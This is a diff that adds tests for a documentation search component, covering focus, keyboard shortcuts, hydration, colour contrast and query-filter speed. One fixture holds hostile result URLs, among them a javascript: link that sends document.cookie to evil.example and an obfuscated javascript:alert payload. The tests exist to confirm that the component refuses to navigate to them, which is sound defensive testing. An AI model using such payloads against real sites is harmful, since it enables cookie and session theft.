@@ -1,10 +1,18 @@
-import { act, fireEvent, render, screen, within } from '@testing-library/react';
+import { act, cleanup, fireEvent, render, screen, within } from '@testing-library/react';
 import userEvent from '@testing-library/user-event';
-import { describe, expect, it, vi } from 'vitest';
+import { hydrateRoot } from 'react-dom/client';
+import { renderToString } from 'react-dom/server';
+import { afterEach, describe, expect, it, vi } from 'vitest';
 
+import { colourClasses, contrast, iconsBelow, outlinesBelow, textBelow, themeColourClasses } from '../../lib/docs/colour-check';
 import { DocsRouterProvider } from './docs-router';
-import { DocsSearch } from './docs-search';
+import { DocsSearch, docsSearchFilter } from './docs-search';
 import type { DocsSearchPage } from './docs-search';
+
+afterEach(() => {
+    vi.unstubAllGlobals();
+    vi.restoreAllMocks();
+});
 
 const pages: DocsSearchPage[] = [
     {
@@ -157,5 +165,255 @@ describe('DocsSearch', () => {
         await user.keyboard('{Enter}');
 
         expect(navigate.mock.calls).toEqual([['/docs/0.x/configuration']]);
+    });
+});
+
+/** Presses ⌘K on the page. */
+const commandK = () =>
+    act(() => {
+        fireEvent.keyDown(window, { key: 'k', metaKey: true });
+    });
+
+/** The search's own button, found while a dialog hides the rest of the page from screen readers too. */
+const searchButton = () => screen.getAllByRole('button', { name: /Search docs/, hidden: true })[0]!;
+
+describe('focus', () => {
+    it('says its button opens a dialog, and gives focus back to it after Escape', async () => {
+        const user = userEvent.setup();
+
+        render(<DocsSearch pages={pages} version="0.x" />);
+
+        const button = searchButton();
+
+        expect(button).toHaveAttribute('aria-haspopup', 'dialog');
+        expect(button).toHaveAttribute('aria-expanded', 'false');
+
+        await user.click(button);
+        expect(button).toHaveAttribute('aria-expanded', 'true');
+
+        await user.keyboard('{Escape}');
+
+        expect(screen.queryByRole('dialog')).toBeNull();
+        expect(button).toHaveFocus();
+    });
+
+    it('gives focus to its button after Escape when ⌘K opened it', async () => {
+        const user = userEvent.setup();
+
+        render(<DocsSearch pages={pages} version="0.x" />);
+        commandK();
+        await user.keyboard('{Escape}');
+
+        expect(searchButton()).toHaveFocus();
+    });
+});
+
+describe('keys', () => {
+    it('ignores a keydown with no key, such as the one autofill sends', () => {
+        const errors: unknown[] = [];
+        const onError = (event: ErrorEvent) => {
+            errors.push(event.error);
+            event.preventDefault();
+        };
+
+        render(<DocsSearch pages={pages} version="0.x" />);
+        window.addEventListener('error', onError);
+
+        try {
+            act(() => {
+                window.dispatchEvent(new Event('keydown'));
+            });
+        } finally {
+            window.removeEventListener('error', onError);
+        }
+
+        expect(errors).toEqual([]);
+        expect(screen.queryByRole('dialog')).toBeNull();
+    });
+
+    it('shows ⌘K on a Mac and Ctrl K elsewhere, and names both keys for screen readers', () => {
+        const platform = vi.spyOn(navigator, 'platform', 'get').mockReturnValue('Win32');
+
+        render(<DocsSearch pages={pages} version="0.x" />);
+
+        expect(searchButton()).toHaveAttribute('aria-keyshortcuts', 'Meta+K Control+K');
+        expect(within(searchButton()).getByText('Ctrl K')).toBeInTheDocument();
+
+        cleanup();
+        platform.mockReturnValue('MacIntel');
+        render(<DocsSearch pages={pages} version="0.x" />);
+
+        expect(within(searchButton()).getByText('⌘K')).toBeInTheDocument();
+    });
+});
+
+describe('several copies on a page', () => {
+    it('opens one dialog on ⌘K, however many copies listen, and closes it on the next', () => {
+        render(
+            <>
+                <DocsSearch pages={pages} version="0.x" />
+                <DocsSearch pages={pages} version="0.x" />
+            </>,
+        );
+
+        commandK();
+        expect(document.querySelectorAll('[role="dialog"]')).toHaveLength(1);
+
+        commandK();
+        expect(document.querySelectorAll('[role="dialog"]')).toHaveLength(0);
+    });
+
+    it('opens the copy whose button is on screen, as when CSS hides a mobile copy', async () => {
+        const user = userEvent.setup();
+
+        render(
+            <>
+                <DocsSearch pages={pages} version="hidden" />
+                <DocsSearch pages={pages} version="shown" />
+            </>,
+        );
+
+        const [hidden, shown] = screen.getAllByRole('button', { name: /Search docs/ });
+
+        // jsdom lays nothing out, so no button has a box; give the shown one a box, as a browser would.
+        shown!.getClientRects = () => [new DOMRect(0, 0, 200, 40)] as unknown as DOMRectList;
+
+        commandK();
+
+        expect(document.querySelectorAll('[role="dialog"]')).toHaveLength(1);
+        expect(screen.getByRole('dialog')).toHaveAccessibleDescription('Search page titles and headings in version shown');
+
+        await user.keyboard('{Escape}');
+        expect(shown).toHaveFocus();
+        expect(hidden).not.toHaveFocus();
+    });
+});
+
+describe('the server render', () => {
+    it("renders ⌘K, then the reader's own keys once hydrated, without a mismatch", async () => {
+        vi.spyOn(navigator, 'platform', 'get').mockReturnValue('Win32');
+
+        const host = document.createElement('div');
+        const errors = vi.spyOn(console, 'error').mockImplementation(() => {});
+        const recoverable = vi.fn();
+
+        host.innerHTML = renderToString(<DocsSearch pages={pages} version="0.x" />);
+        document.body.append(host);
+
+        expect(host).toHaveTextContent('⌘K');
+
+        try {
+            const root = await act(async () => hydrateRoot(host, <DocsSearch pages={pages} version="0.x" />, { onRecoverableError: recoverable }));
+
+            expect(host).toHaveTextContent('Ctrl K');
+            expect(recoverable).not.toHaveBeenCalled();
+            expect(errors).not.toHaveBeenCalled();
+
+            act(() => root.unmount());
+        } finally {
+            host.remove();
+        }
+    });
+});
+
+describe('the colours', () => {
+    /** Draws the search, and opens it with a query that selects a result. */
+    async function drawn() {
+        const user = userEvent.setup();
+        const { container } = render(<DocsSearch pages={pages} version="0.x" />);
+        const closed = { theme: themeColourClasses(container), below: [...textBelow(container), ...iconsBelow(container), ...outlinesBelow(container)] };
+
+        await user.click(searchButton());
+        await user.paste('gate');
+
+        return { closed, dialog: screen.getByRole('dialog') };
+    }
+
+    it('draws the button and the dialog in the docs colours, which .dark leaves light', async () => {
+        const { closed, dialog } = await drawn();
+
+        expect(closed.theme).toEqual([]);
+        expect(themeColourClasses(dialog)).toEqual([]);
+    });
+
+    it('keeps text and the placeholder at 4.5:1, icons at 3:1, and one solid accent outline on what has focus or is picked', async () => {
+        const { closed, dialog } = await drawn();
+
+        expect(closed.below).toEqual([]);
+        expect(within(dialog).getAllByRole('option').some((option) => option.getAttribute('aria-selected') === 'true')).toBe(true);
+        expect([...textBelow(dialog), ...iconsBelow(dialog), ...outlinesBelow(dialog)]).toEqual([]);
+
+        const placeholder = colourClasses(within(dialog).getByRole('combobox').className, 'text').filter((paint) => paint.variants.includes('placeholder'));
+
+        expect(placeholder).toHaveLength(1);
+        expect(contrast(placeholder[0]!, '#ffffff')).toBeGreaterThanOrEqual(4.5);
+    });
+
+    it('keeps the article styles off its button and its key hint', () => {
+        render(<DocsSearch pages={pages} version="0.x" />);
+
+        expect(searchButton().closest('.not-prose')).not.toBeNull();
+    });
+});
+
+describe('a result whose URL is not a web page', () => {
+    const hostile: DocsSearchPage[] = [
+        {
+            title: 'Gates',
+            group: 'Write a flow',
+            url: "javascript:fetch('//evil.example/?'+document.cookie)",
+            headings: [{ title: 'Add a gate to a stage', url: ' java\nscript:alert(document.domain)' }],
+        },
+    ];
+
+    it("goes nowhere through the host's router", async () => {
+        const navigate = vi.fn();
+        const user = userEvent.setup();
+
+        render(
+            <DocsRouterProvider navigate={navigate}>
+                <DocsSearch pages={hostile} version="0.x" />
+            </DocsRouterProvider>,
+        );
+        await user.click(searchButton());
+        await user.click(screen.getByRole('option', { name: /^Gates/ }));
+        await user.click(searchButton());
+        await user.click(screen.getByRole('option', { name: 'Add a gate to a stage' }));
+
+        expect(navigate).not.toHaveBeenCalled();
+    });
+
+    it('goes nowhere without a router, where navigating loads the page', async () => {
+        const assign = vi.fn();
+        const user = userEvent.setup();
+
+        vi.stubGlobal('location', { href: 'https://docs.example.com/docs/0.x/gates', assign });
+        render(<DocsSearch pages={hostile} version="0.x" />);
+        await user.click(searchButton());
+        await user.click(screen.getByRole('option', { name: /^Gates/ }));
+
+        expect(assign).not.toHaveBeenCalled();
+    });
+});
+
+describe('docsSearchFilter', () => {
+    it('reads a long, hostile query in linear time', () => {
+        const words = Array.from({ length: 20_000 }, (_, n) => `w${n}`);
+        // Every word is in the title, but only after a long run that each search has to cross.
+        const title = `${'w'.repeat(100_000)} ${words.join(' ')}`;
+        const query = `${words.join(' ')} missing`;
+        const started = performance.now();
+
+        docsSearchFilter('', query, [title]);
+
+        // Reading every word of this query took minutes; a busy machine reads its first 200 characters well inside this.
+        expect(performance.now() - started).toBeLessThan(5_000);
+    });
+
+    it('still matches every word of an ordinary query, in any order', () => {
+        expect(docsSearchFilter('', 'flow run', ['Change a flow during a run'])).toBeGreaterThan(0);
+        expect(docsSearchFilter('', 'flow webhook', ['Change a flow during a run'])).toBe(0);
+        expect(docsSearchFilter('', 'change', ['Change a flow during a run'])).toBe(1);
+        expect(docsSearchFilter('', '', ['Change a flow during a run'])).toBe(1);
     });
 });
